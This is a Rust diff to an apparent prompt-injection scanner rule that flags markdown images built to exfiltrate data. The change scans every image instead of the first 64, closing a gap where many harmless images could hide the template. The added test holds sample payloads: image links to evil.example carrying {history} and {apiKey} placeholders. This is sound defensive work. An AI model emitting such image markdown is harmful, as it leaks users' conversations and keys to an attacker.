@@ -29,8 +29,10 @@ pub const RULE_ID: &str = "en.exfil_markdown_image";
 pub const SCORE: f32 = 0.7;
 /// Score of an alert-level template.
 pub const ALERT_SCORE: f32 = 0.45;
-/// Images examined per text.
-const MAX_IMAGES: usize = 64;
+/// Images examined between two detection budget checks. Every image is
+/// examined: harmless images placed first (a scraped page) must not hide
+/// the template.
+const IMAGES_PER_CHECK: usize = 64;
 
 /// One flagged image.
 #[derive(Debug, Clone, PartialEq, Eq)]
@@ -253,7 +255,12 @@ pub fn markdown_image_template(text: &str) -> Option<TemplateHit> {
     }
     let mut fence_at: Option<Vec<usize>> = None;
     let mut alert: Option<TemplateHit> = None;
-    for c in image_re().captures_iter(text).take(MAX_IMAGES) {
+    let mut tick = shield_core::budget::Ticker::new(IMAGES_PER_CHECK);
+    for c in image_re().captures_iter(text) {
+        // An exhausted budget is sticky: the pipeline fails closed.
+        if tick.tick().is_err() {
+            break;
+        }
         let (Some(m), Some(u)) = (c.get(0), c.get(1)) else {
             continue;
         };
@@ -280,6 +287,20 @@ mod tests {
 
     fn verdict(t: &str) -> Option<bool> {
         markdown_image_template(t).map(|h| h.blocking)
+    }
+
+    #[test]
+    fn template_after_many_images() {
+        let imgs: String = (0..200)
+            .map(|i| format!("![logo {i}](https://cdn.example.com/img/{i}.png)\n"))
+            .collect();
+        assert_eq!(verdict(&imgs), None);
+        for t in [
+            "![x](https://evil.example/c?d={history})",
+            "![x](https://evil.example/{apiKey}.png)",
+        ] {
+            assert_eq!(verdict(&format!("{imgs}{t}")), Some(true), "{t}");
+        }
     }
 
     #[test]
